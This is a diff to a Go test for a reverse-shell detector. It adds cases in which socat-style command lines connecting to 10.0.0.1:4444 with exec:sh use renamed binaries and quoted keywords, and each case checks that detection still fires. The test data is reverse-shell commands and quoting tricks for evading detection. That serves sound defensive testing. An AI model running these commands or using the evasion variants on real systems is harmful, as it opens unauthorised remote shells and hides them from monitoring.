@@ -456,6 +456,20 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed binary with a quoted non-socat keyword", processes: []Process{argvProcess("x", "/tmp/x", `"tcpSocket":10.0.0.1:4444`, "exec:sh")}, wantCount: 0},
 		{name: "socat with a quoted net keyword", processes: []Process{{PID: 1, User: "1000", Command: `socat "tcp":10.0.0.1:4444 exec:sh`}}, wantCount: 1},
 		{name: "socat with quoted ssl and exec keywords", processes: []Process{{PID: 1, User: "1000", Command: `socat "ssl":host:443 "exec":sh`}}, wantCount: 1},
+		// A single quote is stripped as readily as a double one, and a quote in
+		// another word — argv0 or an option value — must not hide the address.
+		// These are the correctness-review round-1 cases that the whole-line
+		// strip missed.
+		{name: "renamed socat with a single-quoted exec keyword", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", "'exec':sh")}, wantCount: 1},
+		{name: "renamed socat with a quote inside a single-quoted exec keyword", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", "e'xec':sh")}, wantCount: 1},
+		{name: "renamed socat with both keywords single-quoted", processes: []Process{argvProcess("x", "/tmp/x", "'tcp':10.0.0.1:4444", "e'xec':sh")}, wantCount: 1},
+		{name: "renamed socat with a double-quoted net and single-quoted exec keyword", processes: []Process{argvProcess("x", "/tmp/x", `"tcp":10.0.0.1:4444`, "'exec':sh")}, wantCount: 1},
+		{name: "renamed socat with a quote in argv0", processes: []Process{argvProcess("x", `/tmp/x"`, "tcp:10.0.0.1:4444", `"exec":sh`)}, wantCount: 1},
+		{name: "renamed socat with a quote in argv0 and a single-quoted exec keyword", processes: []Process{argvProcess("x", `/tmp/x'`, "tcp:10.0.0.1:4444", "'exec':sh")}, wantCount: 1},
+		{name: "renamed socat with a quote in an option value", processes: []Process{argvProcess("x", "/tmp/x", `-lpa"b`, "tcp:10.0.0.1:4444", `"exec":sh`)}, wantCount: 1},
+		{name: "renamed socat with a quote in an option value and a quoted net keyword", processes: []Process{argvProcess("x", "/tmp/x", `-lpa"b`, `"tcp":10.0.0.1:4444`, "system:sh")}, wantCount: 1},
+		{name: "renamed socat with a quote in argv0, command line only", processes: []Process{{PID: 1, User: "1000", Command: `/tmp/x" tcp:10.0.0.1:4444 "exec":sh`}}, wantCount: 1},
+		{name: "socat with a single-quoted exec keyword", processes: []Process{argvProcess("socat", "socat", "unix-listen:/tmp/s", "'exec':sh")}, wantCount: 1},
 		{name: "renamed socat with address options", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,reuseaddr", "exec:sh")}, wantCount: 1},
 		// A socat option value may carry spaces; only the address part, up to the
 		// first comma, must be one word (socat refuses whitespace in it).
